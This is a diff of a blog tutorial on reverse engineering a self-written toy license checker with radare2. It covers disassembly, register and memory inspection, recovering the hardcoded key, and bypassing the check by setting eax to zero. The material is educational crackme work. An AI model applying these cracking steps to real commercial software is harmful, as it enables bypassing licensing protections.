+│      │    ; CODE XREF from sym.check_key @ 0x564bd73d5313(x)
+│      └──&gt; 0x564bd73d5324      90             nop
+│           0x564bd73d5325      c9             leave
+└           0x564bd73d5326      c3             ret
+            0x564bd73d5327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>Let’s put a breakpoint to the check_key address and step into it. Disassemble it using the 'pd' command.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/29.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="18">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret
+            ; CALL XREF from main @ 0x564bd73d529e(x)
+┌ 73: sym.check_key (int64_t arg1);
+│ `- args(rdi) vars(1:sp[0x10..0x10])
+│           0x564bd73d52de b    55             push rbp
+│           0x564bd73d52df      4889e5         mov rbp, rsp
+│           0x564bd73d52e2      4883ec10       sub rsp, 0x10
+│           0x564bd73d52e6 b    48897df8       mov qword [var_8h], rdi ; arg1
+│           0x564bd73d52ea      488b45f8       mov rax, qword [var_8h]
+│           ;-- rip:
+│           0x564bd73d52ee      488d159e0d..   lea rdx, str.correctkey ; 0x564bd73d6093 ; "correctkey"
+│           0x564bd73d52f5      4889d6         mov rsi, rdx
+│           0x564bd73d52f8      4889c7         mov rdi, rax
+│           0x564bd73d52fb      e870fdffff     call sym.imp.strcmp     ; int strcmp(const char *s1, const char *s2)
+│           0x564bd73d5300      85c0           test eax, eax
+│       ┌─&lt; 0x564bd73d5302      7511           jne 0x564bd73d5315
+│       │   0x564bd73d5304      488d05930d..   lea rax, str.__Correct  ; 0x564bd73d609e ; "&gt; Correct"
+│       │   0x564bd73d530b      4889c7         mov rdi, rax
+│       │   0x564bd73d530e      e81dfdffff     call sym.imp.puts       ; int puts(const char *s)
+│      ┌──&lt; 0x564bd73d5313      eb0f           jmp 0x564bd73d5324
+│      │└─&gt; 0x564bd73d5315      488d058c0d..   lea rax, str.__Incorrect ; 0x564bd73d60a8 ; "&gt; Incorrect"
+│      │    0x564bd73d531c      4889c7         mov rdi, rax
+│      │    0x564bd73d531f      e80cfdffff     call sym.imp.puts       ; int puts(const char *s)
+│      │    ; CODE XREF from sym.check_key @ 0x564bd73d5313(x)
+│      └──&gt; 0x564bd73d5324      90             nop
+│           0x564bd73d5325      c9             leave
+└           0x564bd73d5326      c3             ret
+            0x564bd73d5327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>The str.correctkey will be loaded in rdx. We can then see it pass as argument for strcmp. We also see that the address of our key will be passed in rdi. The strcmp function is called with our key and the correctkey string as arguments. It is not difficult to understand that they will be compared together.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/30.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; ds</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4">rax = 0x7fffd45efa75
+rbx = 0x7fffd45efba8
+rcx = 0x00000000
+rdx = 0x564bd73d6093
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x00000000
+r11 = 0x00000202
+r12 = 0x00000000
+r13 = 0x7fffd45efbb8
+r14 = 0x564bd73d7dd8
+r15 = 0x7f14d36d6020
+rsi = 0x564bfcdcb2a0
+rdi = 0x7fffd45efa75
+rsp = 0x7fffd45efa40
+rbp = 0x7fffd45efa50
+rip = 0x564bd73d52f5
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>Let’s check all these assumptions: By analyzing the rdx register, it contains an address.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/31.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; x @ 0x564bd73d6093</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       9394 9596 9798 999A 9B9C 9D9E 9FA0 A1A2  3456789ABCDEF012
+0x564bd73d6093  636f 7272 6563 746b 6579 003e 2043 6f72  correctkey.&gt; Cor
+0x564bd73d60a3  7265 6374 003e 2049 6e63 6f72 7265 6374  rect.&gt; Incorrect
+0x564bd73d60b3  0001 1b03 3b38 0000 0006 0000 006c efff  ....;8.......l..
+0x564bd73d60c3  ff84 0000 00ec efff ffac 0000 00fc efff  ................
+0x564bd73d60d3  ff54 0000 00e5 f0ff ffc4 0000 00f6 f1ff  .T..............
+0x564bd73d60e3  ffe4 0000 002a f2ff ff04 0100 0014 0000  .....*..........
+0x564bd73d60f3  0000 0000 0001 7a52 0001 7810 011b 0c07  ......zR..x.....
+0x564bd73d6103  0890 0107 1014 0000 001c 0000 00a0 efff  ................
+0x564bd73d6113  ff22 0000 0000 0000 0000 0014 0000 0000  ."..............
+0x564bd73d6123  0000 0000 0001 7a52 0001 7810 011b 0c07  ......zR..x.....
+0x564bd73d6133  0890 0100 0024 0000 001c 0000 00e0 eeff  .....$..........
+0x564bd73d6143  ff80 0000 0000 0e10 460e 184a 0f0b 7708  ........F..J..w.
+0x564bd73d6153  8000 3f1a 3b2a 3324 2200 0000 0014 0000  ..?.;*3$".......
+0x564bd73d6163  0044 0000 0038 efff ff08 0000 0000 0000  .D...8..........
+0x564bd73d6173  0000 0000 001c 0000 005c 0000 0019 f0ff  .........\......
+0x564bd73d6183  ff11 0100 0000 410e 1086 0243 0d06 030c  ......A....C....</pre>
+                    </div>
                 </div>
                 <p>And it is the correct string key that is stored there. (00 are used in C for '\0' the null terminator indicating a program the end of a string).</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/32.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="21,22,23,28">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret
+            ; CALL XREF from main @ 0x564bd73d529e(x)
+┌ 73: sym.check_key (int64_t arg1);
+│ `- args(rdi) vars(1:sp[0x10..0x10])
+│           0x564bd73d52de b    55             push rbp
+│           0x564bd73d52df      4889e5         mov rbp, rsp
+│           0x564bd73d52e2      4883ec10       sub rsp, 0x10
+│           0x564bd73d52e6 b    48897df8       mov qword [var_8h], rdi ; arg1
+│           0x564bd73d52ea      488b45f8       mov rax, qword [var_8h]
+│           0x564bd73d52ee      488d159e0d..   lea rdx, str.correctkey ; 0x564bd73d6093 ; "correctkey"
+│           ;-- rip:
+│           0x564bd73d52f5      4889d6         mov rsi, rdx
+│           0x564bd73d52f8      4889c7         mov rdi, rax
+│           0x564bd73d52fb      e870fdffff     call sym.imp.strcmp     ; int strcmp(const char *s1, const char *s2)
+│           0x564bd73d5300      85c0           test eax, eax
+│       ┌─&lt; 0x564bd73d5302      7511           jne 0x564bd73d5315
+│       │   0x564bd73d5304      488d05930d..   lea rax, str.__Correct  ; 0x564bd73d609e ; "&gt; Correct"
+│       │   0x564bd73d530b      4889c7         mov rdi, rax
+│       │   0x564bd73d530e      e81dfdffff     call sym.imp.puts       ; int puts(const char *s)
+│      ┌──&lt; 0x564bd73d5313      eb0f           jmp 0x564bd73d5324
+│      │└─&gt; 0x564bd73d5315      488d058c0d..   lea rax, str.__Incorrect ; 0x564bd73d60a8 ; "&gt; Incorrect"
+│      │    0x564bd73d531c      4889c7         mov rdi, rax
+│      │    0x564bd73d531f      e80cfdffff     call sym.imp.puts       ; int puts(const char *s)
+│      │    ; CODE XREF from sym.check_key @ 0x564bd73d5313(x)
+│      └──&gt; 0x564bd73d5324      90             nop
+│           0x564bd73d5325      c9             leave
+└           0x564bd73d5326      c3             ret
+            0x564bd73d5327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>Finally we understand that the value returned by the comparison function (strcmp) will be tested and if not equal to zero will jump to the address where the Incorrect string is located. But if the testing is correct it will not jump and load the string 'Correct' in rax. The string in rax is then moved into the rdi register which serves as an argument for the output (puts function).</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/33.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Incorrect
+(17126) Process exited with status=0x0</pre>
+                    </div>
                 </div>
                 <p>Let’s continue the program. Our key entered it displays 'Incorrect'.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/34.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ ./licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1,3">&gt; Enter the license key: yorrectkec
+&gt; You entered key: yorrectkec
+&gt; Correct</pre>
+                    </div>
                 </div>
                 <p>It is easy to crack the key now: The real key is 'correctkey', our key is modified by swapping the first and last letter. We just need to enter 'yorrectkec' as the license key. We get a validation.</p>
                 <p>For the most interested of you, here is the C program of our license checker:</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/licenseChecker.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-lang="c">#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+#include &lt;stdlib.h&gt;
+#define KEY_SIZE 10
+
+char *modify_key(char *key);
+void check_key(char *new_key);
+
+int main(int argc, char *argv[]) {
+  char key[KEY_SIZE+1];
+  printf("&gt; Enter the license key: ");
+  if (fgets(key, sizeof(key), stdin) == NULL) {
+    fprintf(stderr, "Error: Failed to read the key.\n");
+    return EXIT_FAILURE;
+  }
+
+  size_t len = strlen(key);
+
+  if (len &gt; 0 &amp;&amp; key[len - 1] == '\n') {
+    key[len - 1] = '\0';
+  }
+
+  if (len != KEY_SIZE) {
+    fprintf(stderr, "Error: The key must be exactly %d characters long.\n", KEY_SIZE);
+    return EXIT_FAILURE;
+  }
+
+  printf("&gt; You entered key: %s\n", key);
+
+  char *new_key = modify_key(key);
+
+  check_key(new_key);
+
+  return EXIT_SUCCESS;
+}
+
+char *modify_key(char *key) {
+  char temp = key[0];
+  key[0] = key[KEY_SIZE-1];
+  key[KEY_SIZE-1] = temp;
+  return key;
+}
+
+void check_key(char *new_key) {
+  if (strcmp(new_key, "correctkey") == 0)
+    puts("&gt; Correct");
+  else
+    puts("&gt; Incorrect");
+}</pre>
+                    </div>
                 </div>
                 <p>You can download the source code here: <a href="https://github.com/webRemi/Reversing/blob/main/reversing1/licenseChecker.c">licenseChecker.c</a></p>
                 <h2>Quick bypass</h2>
                 <p>We can for sure use quick bypasses to get the job done.</p>
                 <h3>Modifying value in program</h3>
                 <p>By modifying value of eax before it is compared we can trick the program to give us the correct statement.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass1.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; x @ 0x7ffcbd99f815</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       1516 1718 191A 1B1C 1D1E 1F20 2122 2324  56789ABCDEF01234
+0x7ffcbd99f815  736f 6e67 6572 7061 736c 0015 f899 bdfc  songerpasl......
+0x7ffcbd99f825  7f00 000a 0000 0000 0000 0001 0000 0000  ................
+0x7ffcbd99f835  0000 004a 9219 9fe4 7f00 0030 f999 bdfc  ...J.......0....
+0x7ffcbd99f845  7f00 0099 3154 b985 5500 0040 2054 b901  ....1T..U..@ T..
+0x7ffcbd99f855  0000 0048 f999 bdfc 7f00 0048 f999 bdfc  ...H.......H....
+0x7ffcbd99f865  7f00 002b be18 0dd8 23ac ca00 0000 0000  ...+....#.......
+0x7ffcbd99f875  0000 0058 f999 bdfc 7f00 00d8 5d54 b985  ...X........]T..
+0x7ffcbd99f885  5500 0020 c039 9fe4 7f00 002b be9a fdeb  U.. .9.....+....
+0x7ffcbd99f895  5855 352b be1e 29eb 1d65 3500 0000 0000  XU5+..)..e5.....
+0x7ffcbd99f8a5  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7ffcbd99f8b5  0000 0048 f999 bdfc 7f00 0048 f999 bdfc  ...H.......H....
+0x7ffcbd99f8c5  7f00 0000 bbbf 5e9b 9a1b ec0d 0000 0000  ......^.........
+0x7ffcbd99f8d5  0000 0005 9319 9fe4 7f00 0099 3154 b985  ............1T..
+0x7ffcbd99f8e5  5500 00d8 5d54 b985 5500 0000 0000 0000  U...]T..U.......
+0x7ffcbd99f8f5  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7ffcbd99f905  0000 00b0 3054 b985 5500 0040 f999 bdfc  ....0T..U..@....</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">            ;-- rip:
+            0x5585b9543300 b    85c0           test eax, eax
+        ┌─&lt; 0x5585b9543302      7511           jne 0x5585b9543315
+        │   0x5585b9543304      488d05930d..   lea rax, str.__Correct  ; 0x5585b954409e ; "&gt; Correct"
+        │   0x5585b954330b      4889c7         mov rdi, rax
+        │   0x5585b954330e      e81dfdffff     call sym.imp.puts
+       ┌──&lt; 0x5585b9543313      eb0f           jmp 0x5585b9543324
+       │└─&gt; 0x5585b9543315      488d058c0d..   lea rax, str.__Incorrect ; 0x5585b95440a8 ; "&gt; Incorrect"
+       │    0x5585b954331c      4889c7         mov rdi, rax
+       │    0x5585b954331f      e80cfdffff     call sym.imp.puts
+       └──&gt; 0x5585b9543324      90             nop
+            0x5585b9543325      c9             leave
+            0x5585b9543326      c3             ret
+            0x5585b9543327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>We see we entered the wrong key but no panick. This condition test if eax is equal to 0 if yes it will go to 'Correct' otherwise it will jump to 'Incorrect'.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass12.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">rax = 0x00000010
+rbx = 0x7ffcbd99f948
+rcx = 0x00000063
+rdx = 0x5585b9544093
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x7fe49f18af08
+r11 = 0x7fe49f2c7610
+r12 = 0x00000000
+r13 = 0x7ffcbd99f958
+r14 = 0x5585b9545dd8
+r15 = 0x7fe49f39c020
+rsi = 0x5585b9544093
+rdi = 0x7ffcbd99f815
+rsp = 0x7ffcbd99f7e0
+rbp = 0x7ffcbd99f7f0
+rip = 0x5585b9543300
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>We see eax is set to 10 so it will jump to 'Incorrect'.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass13.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; dr eax = 0</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">0x00000010 -&gt; 0x00000000</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; ds</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre>            0x5585b9543300 b    85c0           test eax, eax
+            ;-- rip:
+        ┌─&lt; 0x5585b9543302      7511           jne 0x5585b9543315
+        │   0x5585b9543304      488d05930d..   lea rax, str.__Correct  ; 0x5585b954409e ; "&gt; Correct"
+        │   0x5585b954330b      4889c7         mov rdi, rax
+        │   0x5585b954330e      e81dfdffff     call sym.imp.puts
+       ┌──&lt; 0x5585b9543313      eb0f           jmp 0x5585b9543324
+       │└─&gt; 0x5585b9543315      488d058c0d..   lea rax, str.__Incorrect ; 0x5585b95440a8 ; "&gt; Incorrect"
+       │    0x5585b954331c      4889c7         mov rdi, rax
+       │    0x5585b954331f      e80cfdffff     call sym.imp.puts
+       └──&gt; 0x5585b9543324      90             nop
+            0x5585b9543325      c9             leave
+            0x5585b9543326      c3             ret
+            0x5585b9543327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>We can set the eax register to value 0 to trick program to skip the jump and modify the control flow.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass14.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; ds</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4">            0x5585b9543300 b    85c0           test eax, eax
+        ┌─&lt; 0x5585b9543302      7511           jne 0x5585b9543315
+        │   ;-- rip:
+        │   0x5585b9543304      488d05930d..   lea rax, str.__Correct  ; 0x5585b954409e ; "&gt; Correct"
+        │   0x5585b954330b      4889c7         mov rdi, rax
+        │   0x5585b954330e      e81dfdffff     call sym.imp.puts
+       ┌──&lt; 0x5585b9543313      eb0f           jmp 0x5585b9543324
+       │└─&gt; 0x5585b9543315      488d058c0d..   lea rax, str.__Incorrect ; 0x5585b95440a8 ; "&gt; Incorrect"
+       │    0x5585b954331c      4889c7         mov rdi, rax
+       │    0x5585b954331f      e80cfdffff     call sym.imp.puts
+       └──&gt; 0x5585b9543324      90             nop
+            0x5585b9543325      c9             leave
+            0x5585b9543326      c3             ret
+            0x5585b9543327 ~    004883         add byte [rax - 0x7d], cl</pre>
+                    </div>
                 </div>
                 <p>By modifying it, we changed the program flow to go to the 'Correct' statement.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass15.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x5585b9543300]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Correct
+(7378) Process exited with status=0x0</pre>
+                    </div>
                 </div>
                 <h3>Static analysis</h3>
                 <p>We can use string command or use 'iz' command in r2 to get all the strings in the program.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass2.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ strings -n 10 licenseChecker</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="13">/lib64/ld-linux-x86-64.so.2
+__libc_start_main
+__cxa_finalize
+GLIBC_2.2.5
+GLIBC_2.34
+_ITM_deregisterTMCloneTable
+__gmon_start__
+_ITM_registerTMCloneTable
+&gt; Enter the license key:
+Error: Failed to read the key.
+Error: The key must be exactly %d characters long.
+&gt; You entered key: %s
+correctkey
+&gt; Incorrect
+GCC: (Debian 12.2.0-14) 12.2.0
+crtstuff.c
+deregister_tm_clones
+__do_global_dtors_aux
+completed.0
+__do_global_dtors_aux_fini_array_entry
+frame_dummy
+__frame_dummy_init_array_entry
+licenseChecker.c
+__FRAME_END__
+__GNU_EH_FRAME_HDR
+_GLOBAL_OFFSET_TABLE_
+__libc_start_main@GLIBC_2.34
+_ITM_deregisterTMCloneTable
+puts@GLIBC_2.2.5
+stdin@GLIBC_2.2.5
+strlen@GLIBC_2.2.5
+modify_key
+fgets@GLIBC_2.2.5
+__data_start
+strcmp@GLIBC_2.2.5
+fprintf@GLIBC_2.2.5
+__gmon_start__
+__dso_handle
+_IO_stdin_used
+__bss_start
+fwrite@GLIBC_2.2.5
+__TMC_END__
+_ITM_registerTMCloneTable
+__cxa_finalize@GLIBC_2.2.5
+stderr@GLIBC_2.2.5
+.note.gnu.property
+.note.gnu.build-id
+.note.ABI-tag
+.gnu.version</pre>
+                    </div>
                 </div>
                 <p>Strings command filtering size 10 strings.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass21.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x7fe49f246349]&gt; iz</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="8">[Strings]
+nth paddr      vaddr          len size section type  string
+―――――――――――――――――――――――――――――――――――――――――――――――――――――――――――
+0   0x00002008 0x5585b9544008 25  26   .rodata ascii &gt; Enter the license key:
+1   0x00002028 0x5585b9544028 31  32   .rodata ascii Error: Failed to read the key.\n
+2   0x00002048 0x5585b9544048 51  52   .rodata ascii Error: The key must be exactly %d characters long.\n
+3   0x0000207c 0x5585b954407c 22  23   .rodata ascii &gt; You entered key: %s\n
+4   0x00002093 0x5585b9544093 10  11   .rodata ascii correctkey
+5   0x0000209e 0x5585b954409e 9   10   .rodata ascii &gt; Correct
+6   0x000020a8 0x5585b95440a8 11  12   .rodata ascii &gt; Incorrect</pre>
+                    </div>
                 </div>
                 <p>'iz' command to extract strings from program.</p>
                 <h3>Going direct to the end</h3>
                 <p>We can also go direct to the end of the program before the check_key function to examine memory and see the modified string.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass3.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x55a966c44199]&gt; db 0x55a966c4429b</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x55a966c44199]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Enter the license key: longerpass
+&gt; You entered key: longerpass
+INFO: hit breakpoint at: 0x55a966c4429b</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x55a966c4429b]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">│           ;-- rip:
+│           0x55a966c4429b b    4889c7         mov rdi, rax
+│           0x55a966c4429e      e83b000000     call sym.check_key
+│           0x55a966c442a3      b800000000     mov eax, 0
+│           ; CODE XREFS from main @ 0x55a966c44201(x), 0x55a966c4426a(x)
+│           0x55a966c442a8      c9             leave
+└           0x55a966c442a9      c3             ret</pre>
+                    </div>
                 </div>
                 <p>We can set breakpoint before the check function.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass31.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x55a966c4429b]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">rax = 0x7fff3fe11fb5
+rbx = 0x7fff3fe120e8
+rcx = 0x00000000
+rdx = 0x7fff3fe11fbe
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x00000000
+r11 = 0x00000202
+r12 = 0x00000000
+r13 = 0x7fff3fe120f8
+r14 = 0x55a966c46dd8
+r15 = 0x7f80e4496020
+rsi = 0x55a9a1a662a0
+rdi = 0x7fff3fe11fb5
+rsp = 0x7fff3fe11fa0
+rbp = 0x7fff3fe11fd0
+rip = 0x55a966c4429b
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>Watching for memory location of our entered key.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/bypass32.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x55a966c4429b]&gt; x @ 0x7fff3fe11fb5</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       B5B6 B7B8 B9BA BBBC BDBE BFC0 C1C2 C3C4  56789ABCDEF01234
+0x7fff3fe11fb5  736f 6e67 6572 7061 736c 00b5 1fe1 3fff  songerpasl....?.
+0x7fff3fe11fc5  7f00 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fff3fe11fd5  0000 004a 3229 e480 7f00 00d0 20e1 3fff  ...J2)...... .?.
+0x7fff3fe11fe5  7f00 0099 41c4 66a9 5500 0040 30c4 6601  ....A.f.U..@0.f.
+0x7fff3fe11ff5  0000 00e8 20e1 3fff 7f00 00e8 20e1 3fff  .... .?..... .?.
+0x7fff3fe12005  7f00 0070 4d51 1db8 e531 c500 0000 0000  ...pMQ...1......
+0x7fff3fe12015  0000 00f8 20e1 3fff 7f00 00d8 6dc4 66a9  .... .?.....m.f.
+0x7fff3fe12025  5500 0020 6049 e480 7f00 0070 4d93 227a  U.. `I.....pM."z
+0x7fff3fe12035  9acf 3a70 4d57 79ea 2d30 3a00 0000 0000  ..:pMWy.-0:.....
+0x7fff3fe12045  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fff3fe12055  0000 00e8 20e1 3fff 7f00 00e8 20e1 3fff  .... .?..... .?.
+0x7fff3fe12065  7f00 0000 a9de 5ff3 422e b30d 0000 0000  ......_.B.......
+0x7fff3fe12075  0000 0005 3329 e480 7f00 0099 41c4 66a9  ....3)......A.f.
+0x7fff3fe12085  5500 00d8 6dc4 66a9 5500 0000 0000 0000  U...m.f.U.......
+0x7fff3fe12095  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fff3fe120a5  0000 00b0 40c4 66a9 5500 00e0 20e1 3fff  ....@.f.U... .?.</pre>
+                    </div>
                 </div>
                 <p>See the string in memory with all the changes. So we discover direct the swaping. I really don't like skipping parts like this since i prefer analyzing slowly code and understand what happened.</p>
                 <h2>Conclusion</h2>
